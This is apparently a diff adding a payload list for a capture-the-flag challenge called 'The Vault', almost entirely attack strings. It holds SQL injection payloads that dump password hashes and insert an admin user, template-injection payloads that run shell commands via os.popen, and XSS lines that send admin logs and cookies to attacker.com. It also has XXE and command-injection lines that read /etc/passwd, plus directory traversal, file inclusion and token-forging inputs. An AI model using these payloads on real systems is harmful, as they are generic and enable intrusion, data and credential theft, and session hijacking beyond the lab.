@@ -1,0 +1,171 @@
+# SQL Injection Payloads for The Vault CTF Challenge
+
+# Basic injection tests
+' OR '1'='1
+" OR "1"="1
+' OR 1=1--
+" OR 1=1--
+
+# Union-based injections for user data extraction
+' UNION SELECT 1,username,password_hash,role,secret_data FROM users--
+' UNION SELECT id,username,password_hash,role,secret_data FROM users WHERE role='admin'--
+admin' UNION SELECT 1,2,3,4,secret_data FROM users WHERE role='admin'--
+
+# Encoding bypass attempts
+YWRtaW4nIFVOSU9OIFNFTEVDVCA=  # base64 encoded injection
+%61%64%6d%69%6e%27%20%55%4e%49%4f%4e  # URL encoded injection
+
+# Advanced union injections for vault entries
+' UNION SELECT title,content,access_level,1 FROM vault_entries WHERE access_level > 5--
+' UNION SELECT 'flag',content,10,1 FROM vault_entries ORDER BY access_level DESC--
+
+# Admin logs extraction
+' UNION SELECT action,hidden_flag,timestamp,1 FROM admin_logs--
+' UNION SELECT 'log',hidden_flag,'timestamp',1 FROM admin_logs WHERE hidden_flag LIKE '%CTF%'--
+
+# Information disclosure injections
+' UNION SELECT sqlite_version(),1,2,3--
+' UNION SELECT name,sql,1,2 FROM sqlite_master WHERE type='table'--
+
+# Time-based blind injection
+' AND (SELECT CASE WHEN (1=1) THEN (SELECT COUNT(*) FROM users WHERE username LIKE '%a%') ELSE 0 END)--
+' AND (SELECT CASE WHEN (SUBSTR((SELECT password_hash FROM users WHERE role='admin'),1,1)='$') THEN (SELECT COUNT(*) FROM users) ELSE 0 END)--
+
+# Boolean-based blind injection
+' AND (SELECT COUNT(*) FROM users WHERE role='admin' AND username='admin')=1--
+' AND (SELECT LENGTH(password_hash) FROM users WHERE role='admin')>10--
+
+# Error-based injection
+' AND EXTRACTVALUE(1, CONCAT(0x7e, (SELECT secret_data FROM users WHERE role='admin'), 0x7e))--
+' UNION SELECT 1,1,1,(SELECT secret_data FROM users WHERE role='admin')--
+
+# Second-order injection (for API search)
+search_term' UNION SELECT title,content,access_level FROM vault_entries WHERE access_level>5--
+search_term' UNION SELECT 'flag',hidden_flag,1 FROM admin_logs--
+
+# Stacked queries (if supported)
+'; INSERT INTO users (username,password_hash,role) VALUES ('hacker','hash','admin');--
+'; UPDATE users SET role='admin' WHERE username='testuser';--
+
+# Comment variations
+' OR 1=1 #
+' OR 1=1 /*
+' OR 1=1 %00
+
+# SSTI Payloads for Debug Console
+
+# Basic template injection tests
+{{ 7*7 }}
+{{ 'hello'.upper() }}
+{{ request }}
+{{ config }}
+
+# Configuration disclosure
+{{ config.items() }}
+{{ config.SECRET_KEY }}
+{{ self.__dict__ }}
+
+# Environment disclosure  
+{{ request.environ }}
+{{ request.environ.items() }}
+
+# Python object exploration
+{{ ''.__class__ }}
+{{ ''.__class__.__mro__ }}
+{{ ''.__class__.__mro__[1] }}
+{{ ''.__class__.__mro__[1].__subclasses__() }}
+
+# File system access
+{{ ''.__class__.__mro__[1].__subclasses__()[40]('id').read() }}
+{{ ''.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['sys'].modules['os'].popen('id').read() }}
+
+# Flask application context
+{{ url_for.__globals__ }}
+{{ get_flashed_messages.__globals__ }}
+{{ lipsum.__globals__ }}
+
+# Database access through application context
+{{ get_flashed_messages.__globals__['current_app'].__dict__ }}
+{{ url_for.__globals__['current_app'].config }}
+
+# Advanced RCE payloads
+{{ request.application.__globals__.__builtins__.__import__('os').popen('whoami').read() }}
+{{ ''.__class__.__mro__[1].__subclasses__()[396]('whoami',shell=True,stdout=-1).communicate()[0].strip() }}
+
+# Flag extraction attempts
+{{ config.get('FLAG_PARTS') }}
+{{ get_flashed_messages.__globals__.get('FLAG_PARTS') }}
+
+# Custom function access
+{{ crypto.custom_hash('test') }}
+{{ FLAG_PARTS }}
+
+# XSS Payloads (if applicable)
+
+# Basic XSS
+<script>alert('XSS')</script>
+<img src=x onerror=alert('XSS')>
+<svg onload=alert('XSS')>
+
+# Advanced XSS for data exfiltration
+<script>fetch('/admin/logs').then(r=>r.text()).then(d=>fetch('http://attacker.com/'+btoa(d)))</script>
+<script>document.location='http://attacker.com/'+document.cookie</script>
+
+# Timing Attack Payloads
+
+# Signature characters for timing attack
+0123456789abcdef
+
+# Hash timing test strings
+timing_attack_secret_2025
+TIMING_ATTACK_SECRET_2025
+timing_attack_secret_
+_attack_secret_2025
+
+# Race Condition Payloads
+
+# Concurrent registration usernames
+raceuser1
+raceuser2
+adminrace
+superuser
+
+# LDAP Injection (if applicable)
+*)(uid=*))(|(uid=*
+*)(|(password=*)
+*))%00
+
+# NoSQL Injection (if applicable)
+{"$ne": null}
+{"$regex": ".*"}
+{"$where": "this.username == 'admin'"}
+
+# XML Injection (if applicable)
+<?xml version="1.0"?><!DOCTYPE test [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><test>&xxe;</test>
+
+# Command Injection
+; cat /etc/passwd
+| whoami
+& dir
+`id`
+$(whoami)
+
+# Directory Traversal
+../../../etc/passwd
+..\..\..\..\windows\system32\drivers\etc\hosts
+....//....//....//etc/passwd
+
+# File Inclusion
+php://filter/read=convert.base64-encode/resource=index.php
+file:///etc/passwd
+expect://id
+
+# Authentication Bypass
+admin'--
+admin'/*
+') or '1'='1'--
+') or 1=1#
+
+# Token Manipulation
+{"user_id": "1", "role": "admin", "timestamp": "current"}
+eyJ1c2VyX2lkIjoiMSIsInJvbGUiOiJhZG1pbiJ9  # base64 encoded admin token structure
